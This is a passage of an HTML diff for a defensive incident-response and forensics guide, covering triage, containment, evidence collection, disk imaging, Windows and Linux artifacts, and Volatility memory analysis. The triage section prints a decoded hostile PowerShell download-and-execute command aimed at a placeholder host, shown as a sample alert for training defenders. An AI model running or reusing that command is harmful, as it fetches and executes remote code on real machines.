+<li><label><input type="checkbox" data-k="8.2"><span><b>Executive and technical reports</b> &mdash; one story, different readers</span></label></li>
+<li><label><input type="checkbox" data-k="8.3"><span><b>Legal and regulatory duties</b> &mdash; know who decides and by when</span></label></li>
+<li><label><input type="checkbox" data-k="8.4"><span><b>Metrics</b> &mdash; time to detect, contain and recover</span></label></li>
+<li><label><input type="checkbox" data-k="8.5"><span><b>Blameless reviews</b> &mdash; actions with owners and dates</span></label></li>
+</ul>
+<p class="chk"><b>Mastery check</b>Present an incident to a non-technical person in three minutes.</p>
+<p class="lab"><b>Hands-on</b>Write a full report for the FIN-PC-07 case.</p>
+</li>
+</ol>
+<div class="toc-foot">
+<div><b class="h">Capstone: prove you've mastered it</b><p>Simulate a phishing-to-file-share attack in your own isolated lab, then respond to it as if it were real: triage, contain, image, analyse, build a timeline and deliver a report with one page for leaders.</p></div>
+<div><b class="h">Where to go next in the library</b><ul><li><a href="The%20CySA+%20Picture%20Book.html">The CySA+ Picture Book</a></li><li><a href="The%20Wireshark%20Picture%20Book.html">The Wireshark Picture Book</a></li><li><a href="The%20SSH%20and%20SIEM%20Picture%20Book.html">The SSH and SIEM Picture Book</a></li><li><a href="The%20Active%20Directory%20and%20PowerShell%20Picture%20Book.html">The Active Directory and PowerShell Picture Book</a></li><li><a href="The%20CISSP%20Picture%20Book.html">The CISSP Picture Book</a></li></ul></div>
+</div></div></section>
+<!-- TOC:END -->
+
+
+<!-- THE CYCLE -->
+<section class="spread" id="cycle" data-name="The Cycle">
+  <div class="plate">
+    <svg viewBox="0 0 480 380" role="img" aria-label="The incident response loop: prepare, detect, contain, eradicate, recover, learn">
+      <rect x="176" y="16" width="128" height="50" rx="6" class="k fc"/>
+      <text x="240" y="37.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">Prepare</text>
+      <text x="240" y="53.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">before it starts</text>
+      <rect x="340" y="84" width="124" height="50" rx="6" class="k fm"/>
+      <text x="402" y="105.5" text-anchor="middle" class="lbl" style="fill:#152430">Detect</text>
+      <text x="402" y="121.5" text-anchor="middle" class="sm" style="fill:#152430">is it real?</text>
+      <rect x="340" y="196" width="124" height="50" rx="6" class="k fr"/>
+      <text x="402" y="217.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">Contain</text>
+      <text x="402" y="233.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">stop the spread</text>
+      <rect x="176" y="264" width="128" height="50" rx="6" class="k fv"/>
+      <text x="240" y="285.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">Eradicate</text>
+      <text x="240" y="301.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">remove it all</text>
+      <rect x="16" y="196" width="124" height="50" rx="6" class="k fg"/>
+      <text x="78" y="217.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">Recover</text>
+      <text x="78" y="233.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">back to work</text>
+      <rect x="16" y="84" width="124" height="50" rx="6" class="k s1"/>
+      <text x="78" y="105.5" text-anchor="middle" class="lbl">Learn</text>
+      <text x="78" y="121.5" text-anchor="middle" class="sm">fix the cause</text>
+      <path d="M299.6 66.0L339.7 82.8M334.7 76.6L339.7 82.8M331.7 83.7L339.7 82.8" class="k nf flow"/>
+      <path d="M402.0 134.0L402.0 193.0M405.8 186.0L402.0 193.0M398.2 186.0L402.0 193.0" class="k nf flow"/>
+      <path d="M342.4 246.0L302.3 262.8M310.3 263.7L302.3 262.8M307.3 256.6L302.3 262.8" class="k nf flow"/>
+      <path d="M180.4 264.0L140.3 247.2M145.3 253.4L140.3 247.2M148.3 246.3L140.3 247.2" class="k nf flow"/>
+      <path d="M78.0 196.0L78.0 137.0M74.2 144.0L78.0 137.0M81.8 144.0L78.0 137.0" class="k nf flow"/>
+      <path d="M137.6 84.0L177.7 67.2M169.7 66.3L177.7 67.2M172.7 73.4L177.7 67.2" class="k nf flow"/>
+      <text x="240" y="160" text-anchor="middle" class="lbl">Not a straight line</text>
+      <text x="240" y="180" text-anchor="middle" class="sm">new findings send you back</text>
+      <rect x="16" y="334" width="448" height="36" rx="6" class="k s2"/>
+      <text x="240" y="356.5" text-anchor="middle" class="sm">NIST CSF 2.0: Govern Identify Protect Detect Respond Recover</text>
+    </svg>
+    <div class="caption">PLATE 1 — Most of the work happens before the alert. The rest is a loop, not a line.</div>
+  </div>
+  <div class="leaf">
+    <div class="eyebrow">Chapter 1 · The process</div>
+    <h2>Six steps, and the one people skip</h2>
+    <dl class="terms"><dt>Prepare</dt><dd>contacts, tools, logging, backups, practice</dd><dt>Detect</dt><dd>confirm it, decide how serious it is, open a case</dd><dt>Contain</dt><dd>limit the damage while keeping evidence</dd><dt>Eradicate</dt><dd>remove malware, accounts, back doors and the weakness itself</dd><dt>Recover</dt><dd>restore, watch closely, return to normal</dd><dt>Learn</dt><dd>a blameless review within about two weeks</dd></dl>
+    <p>NIST's current guide, <b>SP 800-61 Revision 3</b> (2025), maps this work onto the six functions of the Cybersecurity Framework 2.0. SANS teaches the same six steps under the name <b>PICERL</b>. Exams may use either.</p>
+    <h3>Your grab bag, ready today</h3>
+    <ol><li>A contact list that works <b>when email is down</b>: phone numbers, on paper.</li><li>Who may switch off a server or cut the internet, by name.</li><li>An offline laptop with your tools, and clean external disks.</li><li>A playbook each for ransomware, stolen password, lost laptop and data leak.</li><li>A tested restore from an <b>offline</b> backup.</li></ol>
+    <div class="trap"><b>Watch out</b><p>Eradicating before you understand the scope is the classic mistake. You remove one back door, the attacker notices, and uses the other two.</p></div>
+    <div class="scen"><b class="h">Try it now</b><p>Run a one-hour tabletop: "It's Friday 17:00 and every file share is encrypted. Who calls whom?" Write down each question nobody could answer.</p></div>
+  </div>
+</section>
+
+<!-- TRIAGE -->
+<section class="spread" id="triage" data-name="Triage">
+  <div class="plate">
+    <svg viewBox="0 0 480 380" role="img" aria-label="An alert passing through questions to become a false alarm, a low case or a critical incident">
+      <rect x="16" y="30" width="110" height="60" rx="6" class="k fr"/>
+      <text x="71" y="56.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">Alert</text>
+      <text x="71" y="72.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">powershell -enc</text>
+      <rect x="186" y="30" width="110" height="60" rx="6" class="k fm"/>
+      <text x="241" y="56.5" text-anchor="middle" class="lbl" style="fill:#152430">Real?</text>
+      <text x="241" y="72.5" text-anchor="middle" class="sm" style="fill:#152430">check context</text>
+      <rect x="354" y="30" width="110" height="60" rx="6" class="k fm"/>
+      <text x="409" y="56.5" text-anchor="middle" class="lbl" style="fill:#152430">How bad?</text>
+      <text x="409" y="72.5" text-anchor="middle" class="sm" style="fill:#152430">who and what</text>
+      <path d="M126.0 60.0L183.0 60.0M176.0 56.2L183.0 60.0M176.0 63.8L183.0 60.0" class="k nf flow"/>
+      <path d="M296.0 60.0L351.0 60.0M344.0 56.2L351.0 60.0M344.0 63.8L351.0 60.0" class="k nf flow"/>
+      <rect x="186" y="130" width="110" height="46" rx="6" class="k s1"/>
+      <text x="241" y="149.5" text-anchor="middle" class="lbl">False alarm</text>
+      <text x="241" y="165.5" text-anchor="middle" class="sm">tune the rule</text>
+      <rect x="354" y="130" width="110" height="46" rx="6" class="k fr"/>
+      <text x="409" y="149.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">SEV 1</text>
+      <text x="409" y="165.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">wake people</text>
+      <path d="M241.0 90.0L241.0 127.0M244.8 120.0L241.0 127.0M237.2 120.0L241.0 127.0" class="k nf "/>
+      <path d="M409.0 90.0L409.0 127.0M412.8 120.0L409.0 127.0M405.2 120.0L409.0 127.0" class="k nf flow"/>
+      <rect x="16" y="200" width="448" height="80" rx="6" class="k fpa"/>
+      <text x="28" y="221" class="lbl">The command, decoded</text>
+      <text x="28" y="239" class="sm">IEX (New-Object Net.WebClient)</text>
+      <text x="28" y="257" class="sm">.DownloadString('http://upd-check.example/a')</text>
+      <rect x="16" y="292" width="448" height="76" rx="6" class="k s2"/>
+      <text x="28" y="313" class="lbl">First ten minutes, write down</text>
+      <text x="28" y="331" class="sm">time (UTC), machine, user, what fired, what you did</text>
+      <text x="28" y="349" class="sm">"02:21 isolated FIN-PC-07 in EDR, by Ama"</text>
+    </svg>
+    <div class="caption">PLATE 2 — Is it real, and how bad is it? Two questions, answered in order, in writing.</div>
+  </div>
+  <div class="leaf">
+    <div class="eyebrow">Chapter 2 · The first ten minutes</div>
+    <h2>Triage: real or not, big or small?</h2>
+    <h3>1 · Is it real?</h3>
+    <p>Get context before you judge it. Which <b>parent process</b> started it? Is it normal for this user at this hour? Has the hash, domain or command been seen elsewhere?</p>
+    <p>Word starting PowerShell is almost never normal. An admin's script at 02:00 might be.</p>
+    <h3>2 · How bad?</h3>
+    <div class="tbl"><table><tr><th>Severity</th><th>Looks like</th><th>Do</th></tr><tr><td>SEV 1</td><td>ransomware, a domain admin, live data theft</td><td>call the team now, any hour</td></tr><tr><td>SEV 2</td><td>one confirmed machine, malware ran</td><td>contain within the hour</td></tr><tr><td>SEV 3</td><td>blocked malware, policy breach</td><td>handle today</td></tr><tr><td>SEV 4</td><td>false alarm</td><td>close it and tune the rule</td></tr></table></div>
+    <h3>3 · Decode the clue</h3>
+    <p>PowerShell's <code>-EncodedCommand</code> is Base64 of UTF-16 text. Decode it without running it, in <b>CyberChef</b> (From Base64 → Decode text UTF-16LE) or on Linux:</p>
+<pre><span class="p">$</span> echo 'SQBFAFgA' | base64 -d | iconv -f UTF-16LE -t UTF-8
+IEX</pre>
+    <p>IEX means "run this text as code", so this command downloads and runs a script without saving a file.</p>
+    <div class="trap"><b>Watch out</b><p>Don't visit the attacker's address from your work machine, and don't upload a private document to a public scanner. Both can tip off the attacker or leak data. Search by <strong>hash</strong> instead.</p></div>
+    <div class="say"><b>Say it like a pro</b><p>"Confirmed at 02:21, one host so far, SEV 2, isolating now, next update in 30 minutes."</p></div>
+  </div>
+</section>
+
+<!-- CONTAIN -->
+<section class="spread" id="contain" data-name="Contain">
+  <div class="plate">
+    <svg viewBox="0 0 480 380" role="img" aria-label="An infected laptop cut off from servers and the attacker, while the security team keeps its connection">
+      <rect x="16" y="30" width="120" height="56" rx="6" class="k fi"/>
+      <text x="76" y="54.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">Attacker</text>
+      <text x="76" y="70.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">C2 server</text>
+      <rect x="180" y="30" width="120" height="56" rx="6" class="k fr"/>
+      <text x="240" y="54.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">FIN-PC-07</text>
+      <text x="240" y="70.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">isolated</text>
+      <rect x="344" y="30" width="120" height="56" rx="6" class="k fg"/>
+      <text x="404" y="54.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">EDR console</text>
+      <text x="404" y="70.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">still connected</text>
+      <path d="M180.0 58.0L139.0 58.0M146.0 61.8L139.0 58.0M146.0 54.2L139.0 58.0" class="k nf lr"/>
+      <path d="M344.0 58.0L303.0 58.0M310.0 61.8L303.0 58.0M310.0 54.2L303.0 58.0" class="k nf flow"/>
+      <rect x="60" y="140" width="110" height="46" rx="6" class="k fc"/>
+      <text x="115" y="167.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">file server</text>
+      <rect x="185" y="140" width="110" height="46" rx="6" class="k fc"/>
+      <text x="240" y="167.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">other PCs</text>
+      <rect x="310" y="140" width="110" height="46" rx="6" class="k fc"/>
+      <text x="365" y="167.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">domain ctrl</text>
+      <path d="M206.7 86.0L144.7 138.1M152.5 136.5L144.7 138.1M147.6 130.6L144.7 138.1" class="k nf dash"/>
+      <path d="M240.0 86.0L240.0 137.0M243.8 130.0L240.0 137.0M236.2 130.0L240.0 137.0" class="k nf dash"/>
+      <path d="M273.3 86.0L335.3 138.1M332.4 130.6L335.3 138.1M327.5 136.5L335.3 138.1" class="k nf dash"/>
+      <rect x="16" y="208" width="218" height="92" rx="6" class="k s3"/>
+      <text x="28" y="229" class="lbl">Do</text>
+      <text x="28" y="247" class="sm">isolate, keep it on</text>
+      <text x="28" y="265" class="sm">disable the account</text>
+      <text x="28" y="283" class="sm">block domain and IP</text>
+      <rect x="246" y="208" width="218" height="92" rx="6" class="k s2"/>
+      <text x="258" y="229" class="lbl">Don't</text>
+      <text x="258" y="247" class="sm">switch it off</text>
+      <text x="258" y="265" class="sm">log in as domain admin</text>
+      <text x="258" y="283" class="sm">wipe it yet</text>
+      <rect x="16" y="316" width="448" height="48" rx="6" class="k fm"/>
+      <text x="240" y="336.5" text-anchor="middle" class="lbl" style="fill:#152430">Also end the sign-in sessions</text>
+      <text x="240" y="352.5" text-anchor="middle" class="sm" style="fill:#152430">a new password alone doesn't log the thief out</text>
+    </svg>
+    <div class="caption">PLATE 3 — Cut the wires, not the power. The machine stays on so its memory can still talk.</div>
+  </div>
+  <div class="leaf">
+    <div class="eyebrow">Chapter 3 · Stop the spread</div>
+    <h2>Containment without destroying evidence</h2>
+    <p><b>Short-term</b> containment buys time: isolate, block, disable. <b>Long-term</b> containment lets the business run while you clean: a separate VLAN, temporary fixes, extra monitoring.</p>
+    <h3>Isolate the machine</h3>
+    <ul><li>Best: <b>network isolation in your EDR</b>. The laptop can talk only to your console.</li><li>Next: move its switch port to a quarantine VLAN.</li><li>Last: pull the cable or turn off Wi-Fi.</li></ul>
+    <h3>Shut out the stolen identity</h3>
+<pre><span class="p">PS&gt;</span> Disable-ADAccount kofi
+<span class="p">PS&gt;</span> Set-ADAccountPassword kofi -Reset -NewPassword (Read-Host -AsSecureString)
+<span class="p">PS&gt;</span> Revoke-MgUserSignInSession -UserId kofi@corp.example   <span class="c"># cloud sessions</span></pre>
+    <p>Then check what the thief may have added: new MFA devices, mailbox forwarding rules, app consents, access keys.</p>
+    <h3>The hard choice</h3>
+    <p>Act now, or watch to learn more? If data is leaving or files are being encrypted, <b>act now</b>. Watching is only for experienced teams, with legal approval and a time limit.</p>
+    <div class="trap"><b>Watch out</b><p>Never sign in to an infected machine with a powerful account. Your password or ticket may be left in memory for the attacker to steal.</p></div>
+    <div class="mem"><b>Remember</b>Ransomware spreading? Isolate widely and quickly. Losing some evidence is better than losing the company.</div>
+    <div class="say"><b>Say it like a pro</b><p>"The host is isolated but powered on, the account is disabled and its sessions are revoked."</p></div>
+  </div>
+</section>
+
+<!-- COLLECT IN ORDER -->
+<section class="spread" id="volatile" data-name="Collect in Order">
+  <div class="plate">
+    <svg viewBox="0 0 480 380" role="img" aria-label="A ladder of evidence from the most short-lived, CPU and memory, down to backups">
+      <rect x="40" y="20" width="400" height="44" rx="6" class="k fr"/>
+      <text x="240" y="46.5" text-anchor="middle" xml:space="preserve" class="sm" style="fill:var(--leaf)">1  CPU, network connections, running processes</text>
+      <rect x="40" y="74" width="400" height="44" rx="6" class="k fm"/>
+      <text x="240" y="100.5" text-anchor="middle" xml:space="preserve" class="sm" style="fill:#152430">2  memory (RAM): keys, commands, hidden code</text>
+      <rect x="40" y="128" width="400" height="44" rx="6" class="k fg"/>
+      <text x="240" y="154.5" text-anchor="middle" xml:space="preserve" class="sm" style="fill:var(--leaf)">3  temporary files, pagefile, live logs</text>
+      <rect x="40" y="182" width="400" height="44" rx="6" class="k fc"/>
+      <text x="240" y="208.5" text-anchor="middle" xml:space="preserve" class="sm" style="fill:var(--leaf)">4  disk</text>
+      <rect x="40" y="236" width="400" height="44" rx="6" class="k fv"/>
+      <text x="240" y="262.5" text-anchor="middle" xml:space="preserve" class="sm" style="fill:var(--leaf)">5  remote logs, backups, paper records</text>
+      <text x="240" y="306" text-anchor="middle" class="sm">gone in seconds at the top, kept for years at the bottom</text>
+      <rect x="16" y="318" width="448" height="54" rx="6" class="k s2"/>
+      <text x="28" y="339" class="lbl">RFC 3227: collect the most volatile first</text>
+      <text x="28" y="357" class="sm">switch it off and rungs 1 and 2 are lost for good</text>
+    </svg>
+    <div class="caption">PLATE 4 — Evidence melts from the top. Start with what disappears first.</div>
+  </div>
+  <div class="leaf">
+    <div class="eyebrow">Chapter 4 · Order of volatility</div>
+    <h2>Collect what melts first</h2>
+    <h3>1 · Record the live state</h3>
+    <p>Run trusted tools from your own USB drive or through EDR, and save the output <b>somewhere else</b>, not on the suspect disk.</p>
+<pre><span class="p">PS&gt;</span> Get-Date -Format o
+<span class="p">PS&gt;</span> Get-CimInstance Win32_Process |
+      Select-Object ProcessId, ParentProcessId, Name, CommandLine
+<span class="p">PS&gt;</span> Get-NetTCPConnection -State Established |
+      Select-Object RemoteAddress, RemotePort, OwningProcess
+<span class="p">PS&gt;</span> quser ; ipconfig /displaydns</pre>
+<pre><span class="p">$</span> date -u ; who -a ; ps auxf ; ss -tunap ; last -F</pre>
+    <h3>2 · Capture memory</h3>
+    <dl class="terms"><dt>WinPmem, DumpIt, FTK Imager</dt><dd>on Windows</dd><dt>LiME, AVML</dt><dd>on Linux</dd><dt>Snapshot</dt><dd>for a virtual machine, a snapshot <b>including memory</b> is the easiest of all</dd></dl>
+    <h3>3 · Take a triage package</h3>
+    <p>You rarely need the whole disk first. <b>KAPE</b> or <b>Velociraptor</b> collects the important files (event logs, registry, Prefetch, browser history) in minutes, from one machine or a thousand.</p>
+    <dl class="terms"><dt>Footprint</dt><dd>every tool you run changes the machine a little. That's acceptable if you write it down</dd><dt>BitLocker</dt><dd>check encryption <b>before</b> power-off and save the recovery key</dd></dl>
+    <div class="trap"><b>Watch out</b><p>A normal restart clears memory and overwrites temporary files. Put a note on the screen: "Do not restart. Security, ext. 4100."</p></div>
+    <div class="mem"><b>Remember</b>Memory before disk, disk before backups.</div>
+  </div>
+</section>
+
+<!-- IMAGE & CUSTODY -->
+<section class="spread" id="image" data-name="Image &amp; Custody">
+  <div class="plate">
+    <svg viewBox="0 0 480 380" role="img" aria-label="A suspect disk copied through a write blocker to an image, with matching hashes and a custody log">
+      <rect x="16" y="30" width="110" height="60" rx="6" class="k fr"/>
+      <text x="71" y="56.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">Suspect disk</text>
+      <text x="71" y="72.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">original</text>
+      <rect x="182" y="30" width="116" height="60" rx="6" class="k fm"/>
+      <text x="240" y="56.5" text-anchor="middle" class="lbl" style="fill:#152430">Write blocker</text>
+      <text x="240" y="72.5" text-anchor="middle" class="sm" style="fill:#152430">read only</text>
+      <rect x="354" y="30" width="110" height="60" rx="6" class="k fg"/>
+      <text x="409" y="56.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">Image file</text>
+      <text x="409" y="72.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">case-041.E01</text>
+      <path d="M126.0 60.0L179.0 60.0M172.0 56.2L179.0 60.0M172.0 63.8L179.0 60.0" class="k nf flow"/>
+      <path d="M298.0 60.0L351.0 60.0M344.0 56.2L351.0 60.0M344.0 63.8L351.0 60.0" class="k nf flow"/>
+      <rect x="16" y="120" width="208" height="48" rx="6" class="k fpa"/>
+      <text x="120" y="140.5" text-anchor="middle" class="lbl">SHA-256 before</text>
+      <text x="120" y="156.5" text-anchor="middle" class="sm">9f2c…e1a7</text>
+      <rect x="256" y="120" width="208" height="48" rx="6" class="k fpa"/>
+      <text x="360" y="140.5" text-anchor="middle" class="lbl">SHA-256 after</text>
+      <text x="360" y="156.5" text-anchor="middle" class="sm">9f2c…e1a7</text>
+      <text x="240" y="150" text-anchor="middle" class="lbl">=</text>
+      <rect x="16" y="190" width="448" height="114" rx="6" class="k s1"/>
+      <text x="28" y="211" class="lbl">Chain of custody</text>
+      <text x="28" y="229" xml:space="preserve" class="sm">03:10  Ama     took disk S/N 7731 from FIN-PC-07</text>
+      <text x="28" y="247" xml:space="preserve" class="sm">03:55  Ama     made image, hashes match</text>
+      <text x="28" y="265" xml:space="preserve" class="sm">04:05  Kofi    received disk, sealed bag 118</text>
+      <text x="28" y="283" xml:space="preserve" class="sm">04:09  Kofi    locked in evidence safe</text>
+      <rect x="16" y="320" width="448" height="44" rx="6" class="k s2"/>
+      <text x="240" y="346.5" text-anchor="middle" class="lbl">work on a copy of the copy, never the original</text>
+    </svg>
+    <div class="caption">PLATE 5 — Same hash, same data. Every pair of hands is on the list.</div>
+  </div>
+  <div class="leaf">
+    <div class="eyebrow">Chapter 5 · Evidence you can defend</div>
+    <h2>Imaging, hashing and custody</h2>
+    <p>A <b>forensic image</b> copies every sector, including deleted files and empty space. An ordinary file copy misses those and changes dates.</p>
+    <h3>Make the image</h3>
+<pre><span class="p">$</span> sudo blockdev --setro /dev/sdb                 <span class="c"># read-only, software only</span>
+<span class="p">$</span> sudo dc3dd if=/dev/sdb of=case-041.dd hash=sha256 log=case-041.log
+<span class="p">$</span> sha256sum case-041.dd</pre>
+    <p>On Windows, <b>FTK Imager</b> makes an <code>.E01</code> image and checks its own hash.</p>
+    <h3>Look inside without changing it</h3>
+<pre><span class="p">$</span> mmls case-041.dd                               <span class="c"># partitions</span>
+<span class="p">$</span> sudo mount -o ro,loop,noexec,offset=$((2048*512)) case-041.dd /mnt/ev</pre>
+    <p><b>Autopsy</b> (free) does the same with a window: timeline, deleted files, web history, keyword search.</p>
+    <dl class="terms"><dt>Write blocker</dt><dd>hardware that physically prevents writes</dd><dt>Hash</dt><dd>a fingerprint; change one bit and it is completely different</dd><dt>E01</dt><dd>compressed image with case notes and built-in checks</dd><dt>Custody log</dt><dd>who, what, when, where, why, for <b>every</b> handover</dd></dl>
+    <div class="trap"><b>Watch out</b><p>SSDs quietly erase deleted data in the background (TRIM). Deleted files that would survive on a hard disk may already be gone, and taking the image late makes it worse.</p></div>
+    <div class="say"><b>Say it like a pro</b><p>"I hashed it before and after, worked from a copy, and every handover is signed."</p></div>
+  </div>
+</section>
+
+<!-- WINDOWS & LINUX CLUES -->
+<section class="spread" id="artifacts" data-name="Windows &amp; Linux Clues">
+  <div class="plate">
+    <svg viewBox="0 0 480 380" role="img" aria-label="Four questions, each answered by two system artifacts">
+      <rect x="16" y="16" width="218" height="104" rx="6" class="k s1"/>
+      <text x="28" y="37" class="lbl">Did it run?</text>
+      <text x="28" y="55" class="sm">Prefetch</text>
+      <text x="28" y="73" class="sm">event 4688 / Sysmon 1</text>
+      <text x="28" y="91" class="sm">Amcache (hash)</text>
+      <rect x="246" y="16" width="218" height="104" rx="6" class="k s3"/>
+      <text x="258" y="37" class="lbl">Who signed in?</text>
+      <text x="258" y="55" class="sm">4624 success</text>
+      <text x="258" y="73" class="sm">4625 failure</text>
+      <text x="258" y="91" class="sm">logon type 3, 10</text>
+      <rect x="16" y="130" width="218" height="104" rx="6" class="k s2"/>
+      <text x="28" y="151" class="lbl">How does it stay?</text>
+      <text x="28" y="169" class="sm">Run keys, services</text>
+      <text x="28" y="187" class="sm">scheduled tasks 4698</text>
+      <text x="28" y="205" class="sm">WMI, startup folder</text>
+      <rect x="246" y="130" width="218" height="104" rx="6" class="k fpa"/>
+      <text x="258" y="151" class="lbl">What was opened?</text>
+      <text x="258" y="169" class="sm">LNK and Jump Lists</text>
+      <text x="258" y="187" class="sm">shellbags</text>
+      <text x="258" y="205" class="sm">browser history</text>
+      <rect x="16" y="246" width="448" height="122" rx="6" class="k fi"/>
+      <text x="28" y="267" class="lbl" style="fill:var(--leaf)">FIN-PC-07</text>
+      <text x="28" y="285" xml:space="preserve" class="sm" style="fill:var(--leaf)">02:13  outlook.exe opened invoice.docm</text>
+      <text x="28" y="303" xml:space="preserve" class="sm" style="fill:var(--leaf)">02:14  winword.exe started powershell.exe</text>
+      <text x="28" y="321" xml:space="preserve" class="sm" style="fill:var(--leaf)">02:15  task "UpdateCheck" created</text>
+      <text x="28" y="339" xml:space="preserve" class="sm" style="fill:var(--leaf)">02:16  type 3 logon to FILE01 as kofi</text>
+    </svg>
+    <div class="caption">PLATE 6 — Windows writes a diary about itself. You just need to know which page to open.</div>
+  </div>
+  <div class="leaf">
+    <div class="eyebrow">Chapter 6 · Reading the traces</div>
+    <h2>Where the machine keeps its secrets</h2>
+    <div class="tbl"><table><tr><th>Question</th><th>Windows</th><th>Linux</th></tr><tr><td>Ran?</td><td>Prefetch, Amcache, 4688</td><td><code>~/.bash_history</code>, auditd</td></tr><tr><td>Signed in?</td><td>4624, 4625, 4672</td><td><code>last</code>, <code>lastb</code>, auth.log / secure</td></tr><tr><td>Persists?</td><td>Run keys, tasks, services 7045</td><td>cron, systemd units, <code>authorized_keys</code></td></tr><tr><td>Changed?</td><td><code>$MFT</code>, USN journal</td><td><code>find -newermt</code>, <code>rpm -Va</code></td></tr></table></div>
+    <h3>Ask the event log</h3>
+<pre><span class="p">PS&gt;</span> Get-WinEvent -FilterHashtable @{LogName='Security'; Id=4624;
+      StartTime='2026-12-01 02:00'; EndTime='2026-12-01 03:00'}
+<span class="p">PS&gt;</span> Get-ScheduledTask | Where-Object TaskPath -eq '\'
+<span class="p">PS&gt;</span> Get-ItemProperty HKLM:\Software\Microsoft\Windows\CurrentVersion\Run</pre>
+<pre><span class="p">$</span> sudo find /etc /usr/bin /tmp -newermt '2026-12-01 02:00' ! -newermt '2026-12-01 03:00'
+<span class="p">$</span> systemctl list-timers --all ; sudo cat /var/spool/cron/*</pre>
+    <h3>Logon types to remember</h3>
+    <dl class="terms"><dt>2</dt><dd>at the keyboard</dd><dt>3</dt><dd>over the network, such as a file share</dd><dt>5</dt><dd>a service</dd><dt>10</dt><dd>Remote Desktop</dd></dl>
+    <h3>Free tools</h3>
+    <p>Eric Zimmerman's tools (PECmd, MFTECmd, EvtxECmd), <b>Hayabusa</b> or <b>Chainsaw</b> for scanning event logs with Sigma rules, and <b>Autoruns</b> for start-up entries.</p>
+    <div class="trap"><b>Watch out</b><p>ShimCache and Amcache show that a file <strong>was there</strong>. On their own they don't prove it ran. Say so in your report.</p></div>
+    <div class="say"><b>Say it like a pro</b><p>"Word started PowerShell, PowerShell made a task, and a minute later that account touched the file server."</p></div>
+  </div>
+</section>
+
+<!-- MEMORY -->
+<section class="spread" id="memory" data-name="Memory">
+  <div class="plate">
+    <svg viewBox="0 0 480 380" role="img" aria-label="A process tree found in memory, with Word starting PowerShell that is connected to an attacker">
+      <rect x="16" y="20" width="120" height="40" rx="6" class="k s1"/>
+      <text x="76" y="44.5" text-anchor="middle" class="sm">explorer.exe</text>
+      <rect x="60" y="76" width="120" height="40" rx="6" class="k s1"/>
+      <text x="120" y="100.5" text-anchor="middle" class="sm">outlook.exe</text>
+      <rect x="104" y="132" width="120" height="40" rx="6" class="k fm"/>
+      <text x="164" y="156.5" text-anchor="middle" class="sm" style="fill:#152430">winword.exe</text>
+      <rect x="148" y="188" width="140" height="40" rx="6" class="k fr"/>
+      <text x="218" y="212.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">powershell.exe</text>
+      <rect x="340" y="188" width="124" height="40" rx="6" class="k fi"/>
+      <text x="402" y="204.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">203.0.113.66</text>
+      <text x="402" y="220.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">port 443</text>
+      <path d="M36 60V96H60" class="k nf"/>
+      <path d="M80 116V152H104" class="k nf"/>
+      <path d="M124 172V208H148" class="k nf"/>
+      <path d="M288.0 208.0L337.0 208.0M330.0 204.2L337.0 208.0M330.0 211.8L337.0 208.0" class="k nf lr"/>
+      <rect x="250" y="20" width="214" height="134" rx="6" class="k fpa"/>
+      <text x="262" y="41" class="lbl">Only in memory</text>
+      <text x="262" y="59" class="sm">decrypted commands</text>
+      <text x="262" y="77" class="sm">injected code</text>
+      <text x="262" y="95" class="sm">passwords and keys</text>
+      <text x="262" y="113" class="sm">open connections</text>
+      <text x="262" y="131" class="sm">deleted programs</text>
+      <rect x="16" y="250" width="448" height="114" rx="6" class="k s2"/>
+      <text x="28" y="271" class="lbl">Things that look wrong</text>
+      <text x="28" y="289" class="sm">Office starting PowerShell or cmd</text>
+      <text x="28" y="307" class="sm">svchost.exe whose parent is not services.exe</text>
+      <text x="28" y="325" class="sm">a name that's nearly right: scvhost.exe, lsasss.exe</text>
+      <text x="28" y="343" class="sm">memory marked read + write + execute</text>
+    </svg>
+    <div class="caption">PLATE 7 — Malware can avoid the disk, but it can't run without memory.</div>
+  </div>
+  <div class="leaf">
+    <div class="eyebrow">Chapter 7 · Fileless attacks</div>
+    <h2>Reading memory with Volatility 3</h2>
+    <p>Some malware never saves a file. The memory image may be your only copy.</p>
+<pre><span class="p">$</span> vol -f fin07.raw windows.info
+<span class="p">$</span> vol -f fin07.raw windows.pstree          <span class="c"># who started whom</span>
+<span class="p">$</span> vol -f fin07.raw windows.cmdline         <span class="c"># full commands</span>
+<span class="p">$</span> vol -f fin07.raw windows.netscan         <span class="c"># connections, even closed ones</span>
+<span class="p">$</span> vol -f fin07.raw windows.malfind         <span class="c"># possible injected code</span>
+<span class="p">$</span> vol -f fin07.raw windows.dumpfiles --pid 4312</pre>
+    <h3>A good order</h3>
+    <ol><li><b>pstree</b>: find a strange parent or a misspelled name.</li><li><b>cmdline</b>: what was it told to do?</li><li><b>netscan</b>: whom is it talking to?</li><li><b>malfind</b>: is code hiding inside a normal process?</li><li><b>Dump and hash</b>: compare with threat intelligence, and scan with <b>YARA</b>.</li></ol>
+    <dl class="terms"><dt>Injection</dt><dd>malicious code running inside a trusted process</dd><dt>Hollowing</dt><dd>start a real program, empty it, fill it with malware</dd><dt>LSASS</dt><dd>the process that holds credentials; reading it is a big red flag</dd></dl>
